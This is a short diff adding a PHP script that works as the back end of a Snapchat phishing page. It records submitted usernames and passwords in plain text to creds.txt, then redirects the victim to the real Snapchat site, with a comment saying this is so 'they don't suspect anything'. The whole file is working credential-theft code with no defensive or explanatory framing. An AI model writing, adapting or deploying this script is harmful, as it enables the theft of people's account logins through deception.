@@ -1,0 +1,14 @@
+<?php
+// Get the submitted data
+$username = $_POST['username'];
+$password = $_POST['password'];
+
+// Save to a file named 'creds.txt'
+$file = fopen("creds.txt", "a");
+fwrite($file, "Username: $username | Password: $password\n");
+fclose($file);
+
+// Redirect user to real Snapchat so they don't suspect anything
+header("Location: https://www.snapchat.com");
+exit();
+?>
